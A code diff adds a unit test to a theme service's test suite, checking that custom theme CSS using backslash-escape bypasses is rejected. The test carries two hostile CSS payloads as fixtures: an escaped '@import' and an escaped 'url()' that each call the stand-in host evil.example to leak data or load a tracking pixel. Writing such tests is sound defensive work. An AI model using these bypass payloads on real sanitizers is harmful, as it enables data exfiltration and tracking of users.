@@ -168,4 +168,29 @@ describe('theme-service', () => {
     expect(overflow.errorCode).toBe('THEME_LIMIT_REACHED')
     vi.restoreAllMocks()
   })
+
+  it('blocks CSS Level 3 non-hex backslash escape bypasses in custom theme CSS (Pass 3)', () => {
+    const service = new IntelligenceUiThemeService()
+    const escapedImport = service.setTheme({
+      themeId: 'escaped-import',
+      theme: {
+        name: 'Escaped Import',
+        appearance: 'dark',
+        css: '@\\import "https://evil.example/leak.css";'
+      }
+    })
+    expect(escapedImport.ok).toBe(false)
+    expect(escapedImport.errorCode).toBe('THEME_CSS_REJECTED')
+
+    const escapedUrl = service.setTheme({
+      themeId: 'escaped-url',
+      theme: {
+        name: 'Escaped URL',
+        appearance: 'dark',
+        css: '.x { background: u\\rl(https://evil.example/pixel.png); }'
+      }
+    })
+    expect(escapedUrl.ok).toBe(false)
+    expect(escapedUrl.errorCode).toBe('THEME_CSS_REJECTED')
+  })
 })
